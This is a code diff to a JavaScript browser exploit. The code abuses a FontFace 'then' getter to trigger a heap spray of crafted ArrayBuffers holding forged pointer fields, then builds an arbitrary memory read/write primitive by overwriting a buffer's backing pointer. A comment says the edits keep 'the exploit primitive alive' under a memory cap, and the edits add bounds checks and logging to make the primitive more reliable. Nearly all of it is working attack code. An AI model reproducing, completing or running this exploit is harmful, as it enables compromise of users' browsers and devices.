@@ -37,7 +37,11 @@ function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
 function swarm(){
-  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=(s===15?128:64); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+  /* Keep the exploit primitive alive but cap allocations for the 14.05
+     browser memory limit: 5 sizes x 24 buffers instead of 448 buffers. */
+  pool=[];
+  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=24; for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+  plog("X1408S-SWARM-CAP","n="+pool.length);
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
@@ -395,8 +399,8 @@ function run(){
             var big=new DataView(srcView.buffer);
             var bufField=bufferPtr+BigInt(dataOff);
             var RW={ base:0n, view:null,
-              setWindow:function(base){ var nb=base & ~0xffffffffn; if(nb===this.base && this.view) return this; big.setBigUint64(Number(bufField-heapBase), nb, true); this.view=new DataView(srcView.buffer); this.base=nb; return this; },
-              _o:function(addr){ this.setWindow(addr); return Number(addr-this.base); },
+              setWindow:function(base){ var nb=base & ~0xffffffffn; if(nb===this.base && this.view) return this; var bo=Number(bufField-heapBase); if(!Number.isSafeInteger(bo) || bo<0 || bo+8>srcView.buffer.byteLength) throw new RangeError("RW-window offset out of bounds: 0x"+bo.toString(16)); try{ big.setBigUint64(bo, nb, true); }catch(e){ plog("X1408S-RW-ERR",String(e)+" bo=0x"+bo.toString(16)+" nb=0x"+nb.toString(16)); throw e; } this.view=new DataView(srcView.buffer); this.base=nb; return this; },
+              _o:function(addr){ this.setWindow(addr); var o=Number(addr-this.base); if(!Number.isSafeInteger(o) || o<0 || o>=srcView.buffer.byteLength) throw new RangeError("RW-address offset out of bounds: 0x"+o.toString(16)); return o; },
               read8:function(addr){ var o=this._o(addr); return this.view.getUint8(o); },
               read16:function(addr){ var o=this._o(addr); return this.view.getUint16(o,true); },
               read32:function(addr){ var o=this._o(addr); return this.view.getUint32(o,true); },
